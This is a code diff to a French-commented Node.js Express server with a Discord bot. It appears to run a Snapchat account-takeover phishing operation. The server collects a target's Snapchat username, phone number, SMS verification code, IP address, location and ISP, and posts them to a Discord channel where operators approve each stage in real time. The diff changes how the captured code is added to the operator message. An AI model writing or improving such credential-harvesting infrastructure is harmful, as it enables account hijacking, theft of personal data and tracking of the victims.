@@ -1,3 +1,4 @@
+
 const express = require("express");
 const cors = require("cors");
 const path = require("path");
@@ -10,7 +11,6 @@ const DISCORD_TOKEN = process.env.DISCORD_TOKEN;
 const ADMIN_USER_ID = process.env.ADMIN_USER_ID || "1023917744145563658";
 const TURNSTILE_SECRET = process.env.TURNSTILE_SECRET;
 
-// Liste des admins autorisés à recevoir le ping et à cliquer sur les boutons
 const AUTHORIZED_USERS = [
     "1023917744145563658",  // Toi (313)
     "1494054600028717267",  // 2ᵉ admin
@@ -21,7 +21,6 @@ if (!TURNSTILE_SECRET) console.warn("⚠️  TURNSTILE_SECRET manquant — anti-
 
 /* ============ CONFIG DES PAGES ============ */
 const PAGE_TOKENS = {
-    // 313
     "566a163e-e257-4b79-8297-0285ab6c7ed5": {
         channelId: "1560668837018337311",
         userId: "1023917744145563658",
@@ -29,7 +28,6 @@ const PAGE_TOKENS = {
 };
 
 /* ============ STOCKAGE ============ */
-// sessions[sessionId] = { status, channelId, ..., messageId, codeSessionId }
 const sessions = new Map();
 const codeSessions = new Map();
 
@@ -157,8 +155,6 @@ app.post("/api/session", async (req, res) => {
         });
 
         const message = await sendPhoneValidationMessage(sessionId, channelId, targetUserId, sessions.get(sessionId).data);
-        
-        // On stocke l'ID du message pour pouvoir le modifier plus tard
         sessions.get(sessionId).messageId = message.id;
 
         res.json({ sessionId, status: "pending" });
@@ -177,7 +173,7 @@ app.get("/api/session/:id", (req, res) => {
     res.json({ status: session.status });
 });
 
-// Route 3 : Envoi du code → modifie le premier message Discord
+// Route 3 : Envoi du code → modifie le message existant pour ajouter le code
 app.post("/api/session/:id/code", async (req, res) => {
     const { id } = req.params;
     if (!/^[a-f0-9]{48}$/.test(id)) return res.status(400).json({ error: "ID invalide" });
@@ -204,8 +200,7 @@ app.post("/api/session/:id/code", async (req, res) => {
             data: session.data
         });
 
-        // Modifie le message existant
-        await updateToCodeMessage(session.channelId, session.messageId, session.codeSessionId, session.targetUserId, {
+        await updateWithCode(session.channelId, session.messageId, session.codeSessionId, session.targetUserId, {
             ...session.data,
             code
         });
@@ -269,29 +264,30 @@ client.on("interactionCreate", async (interaction) => {
         return interaction.reply({ content: "⚠️ Déjà traitée.", ephemeral: true });
     }
 
-    // --- LOGIQUE NUMÉRO ACCEPTÉ ---
+    // --- CAS 1 : Acceptation du NUMÉRO ---
     if (action === "accept" && !isCodeSession) {
         session.status = "accepted";
-        // Au lieu de supprimer les boutons, on les remplace par ceux du CODE
-        const newRow = new ActionRowBuilder().addComponents(
-            new ButtonBuilder().setCustomId(`accept:code_${session.codeSessionId}`).setLabel("Accepter le code").setEmoji("✅").setStyle(ButtonStyle.Secondary),
-            new ButtonBuilder().setCustomId(`deny:code_${session.codeSessionId}`).setLabel("Refuser").setEmoji("❌").setStyle(ButtonStyle.Secondary)
+        
+        // On DÉSACTIVE les boutons (ils deviennent gris et inutilisables)
+        const disabledRow = new ActionRowBuilder().addComponents(
+            new ButtonBuilder().setCustomId(`disabled_accept:${sessionId}`).setLabel("En attente du code...").setEmoji("⏳").setStyle(ButtonStyle.Secondary).setDisabled(true)
         );
+
         await interaction.update({
-            content: `<@${interaction.user.id}> a ✅ **accepté** le numéro. En attente du code...`,
-            components: [newRow]
+            content: `<@${interaction.user.id}> a ✅ **accepté le numéro**. En attente du code de vérification de la part de la cible...`,
+            components: [disabledRow]
         });
     } 
-    // --- LOGIQUE CODE ACCEPTÉ ---
+    // --- CAS 2 : Acceptation du CODE ---
     else if (action === "accept" && isCodeSession) {
         session.status = "accepted";
         await interaction.update({
-            content: `<@${interaction.user.id}> a ✅ **accepté** le code.`,
+            content: `<@${interaction.user.id}> a ✅ **accepté le code**.`,
             embeds: interaction.message.embeds,
             components: []
         });
     } 
-    // --- LOGIQUE REFUSÉ ---
+    // --- CAS 3 : Refus ---
     else if (action === "deny") {
         session.status = "denied";
         await interaction.update({
@@ -309,7 +305,7 @@ function buildAdminPing() {
     return AUTHORIZED_USERS.map(id => `<@${id}>`).join(" ");
 }
 
-// Message 1 : validation du NUMÉRO (retourne le message)
+// Message 1 : validation du NUMÉRO
 async function sendPhoneValidationMessage(sessionId, channelId, targetUserId, data) {
     const channel = await client.channels.fetch(channelId).catch(() => null);
     if (!channel) throw new Error(`Salon ${channelId} introuvable`);
@@ -342,24 +338,34 @@ async function sendPhoneValidationMessage(sessionId, channelId, targetUserId, da
     return await channel.send({ content: buildAdminPing(), embeds: [embed], components: [row] });
 }
 
-// Modifie le message pour afficher le CODE
-async function updateToCodeMessage(channelId, messageId, codeSessionId, targetUserId, data) {
+// Met à jour le message existant en AJOUTANT juste le code de vérification
+async function updateWithCode(channelId, messageId, codeSessionId, targetUserId, data) {
     const channel = await client.channels.fetch(channelId).catch(() => null);
     if (!channel) throw new Error(`Salon ${channelId} introuvable`);
     
     const message = await channel.messages.fetch(messageId).catch(() => null);
     if (!message) throw new Error(`Message ${messageId} introuvable`);
 
+    // On récupère l'embed actuel pour ne pas tout perdre
+    const oldEmbed = message.embeds[0];
+    if (!oldEmbed) throw new Error("Embed introuvable sur le message");
+
     const codeBlock = (txt) => "```\n" + txt + "\n```";
 
-    const embed = new EmbedBuilder()
-        .setAuthor({ name: "🔢 Vérification du code à 4 chiffres" })
-        .setTitle("**Snap+ — Validation du code SMS**")
-        .setDescription("> Le numéro a été accepté.\n> Cliquez sur **✅ Accepter** ou **❌ Refuser** pour valider le code.")
+    // On recrée l'embed avec les mêmes champs + le champ code
+    const newEmbed = new EmbedBuilder()
+        .setAuthor({ name: oldEmbed.author.name })
+        .setTitle(oldEmbed.title)
+        .setDescription("> Le numéro a été accepté. Le code de vérification a été ajouté.\n> Cliquez sur **✅ Accepter** ou **❌ Refuser** pour valider le code.")
         .setColor(0x2F3136)
         .addFields(
+            { name: "👤  Pseudo Snapchat", value: codeBlock(data.username), inline: false },
             { name: "📱  Numéro de téléphone", value: codeBlock(data.phone), inline: false },
-            { name: "🔢  Code reçu", value: codeBlock(data.code), inline: false }
+            { name: "🌐  Adresse IP", value: codeBlock(data.ip), inline: false },
+            { name: "📍  Localisation", value: codeBlock([data.city, data.region, data.country].filter(x => x && x !== "—").join(", ") || "Non disponible"), inline: true },
+            { name: "🏢  Fournisseur d'accès", value: codeBlock((data.isp && data.isp !== "—") ? data.isp : "Non disponible"), inline: true },
+            // ⬇️ LE NOUVEAU CHAMP CODE ICI
+            { name: "🔢  Code de vérification", value: codeBlock(data.code), inline: false }
         )
         .setFooter({ text: "Eclipse Facture • Étape 2/2 — Validation du code" })
         .setTimestamp();
@@ -369,5 +375,6 @@ async function updateToCodeMessage(channelId, messageId, codeSessionId, targetUs
         new ButtonBuilder().setCustomId(`deny:code_${codeSessionId}`).setLabel("Refuser").setEmoji("❌").setStyle(ButtonStyle.Secondary)
     );
 
-    await message.edit({ content: buildAdminPing(), embeds: [embed], components: [row] });
+    // On édite le message avec les nouveaux boutons actifs
+    await message.edit({ content: buildAdminPing(), embeds: [newEmbed], components: [row] });
 }
